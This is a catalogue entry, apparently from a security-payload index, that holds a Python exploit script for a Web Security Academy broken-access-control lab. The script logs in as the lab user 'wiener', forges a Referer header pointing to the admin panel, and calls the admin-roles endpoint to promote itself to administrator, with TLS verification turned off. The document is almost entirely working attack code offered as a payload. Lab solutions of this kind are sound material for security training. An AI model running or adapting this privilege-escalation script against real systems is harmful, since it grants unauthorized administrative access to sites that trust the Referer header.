@@ -1,0 +1,19 @@
+id: wsa/broken-access-control/lab-13/access_control_lab_13.py
+title: access_control_lab_13.py
+category: Payloads
+tool: null
+vuln_class: Broken Access Control
+tags:
+- wsa
+- broken-access-control
+- python
+source_repo: Web-Security-Academy-Series
+source_path: broken-access-control/lab-13/access_control_lab_13.py
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/broken-access-control/lab-13/access_control_lab_13.py
+source_license: GPL-3.0-or-later
+upstream_hash: 3015c708861605b4d1deaa7c3f36987951fb4e06cb4d4e2a55c0d63bee4d470e
+ingest_hash: a6415e8a69859a30cf72a6244d6cab521e8be11cb01b1b9c63c813b77813c5ed
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "# access_control_lab_13.py\n\n```python\n#!/usr/bin/env python3\n\nimport requests\nimport sys\nimport urllib3\nfrom bs4 import BeautifulSoup\nimport re \n\nurllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)\n\nproxies = {'http': 'http://127.0.0.1:8080', 'https': 'http://127.0.0.1:8080'}\n\ndef upgrade_wiener_user(s, url):\n\n    # Login as the wiener user\n    login_url = url + '/login'\n    data_login = {'username': 'wiener', 'password': 'peter'}\n    r = s.post(login_url, data=data_login, verify=False, proxies=proxies)\n    res = r.text\n    if 'Log out' in res:\n        print(\"(+) Successfully logged in as the wiener user...\")\n\n        # Upgrade the user\n        print(\"(+) Upgrading user to administrator...\")\n        upgrade_url = url + '/admin-roles?username=wiener&action=upgrade'\n        headers = {'Referer': url + '/admin'}\n        r = s.get(upgrade_url, headers=headers, verify=False, proxies=proxies)\n        if r.status_code == 200:\n            print(\"(+) Successfully upgraded user to administrator.\")\n        else:\n            print(\"(-) Could not upgrade user to administrator.\")\n            sys.exit(-1)\n    else:\n        print(\"(-) Could not login as the wiener user.\")\n        sys.exit(-1)\n\ndef main():\n    if len(sys.argv) != 2:\n        print(\"(+) Usage: %s <url>\" % sys.argv[0])\n        print(\"(+) Example: %s www.example.com\" % sys.argv[0])\n        sys.exit(-1)\n    \n    s = requests.Session()\n    url = sys.argv[1]\n    upgrade_wiener_user(s, url)\n\nif __name__ == \"__main__\":\n    main()\n```"
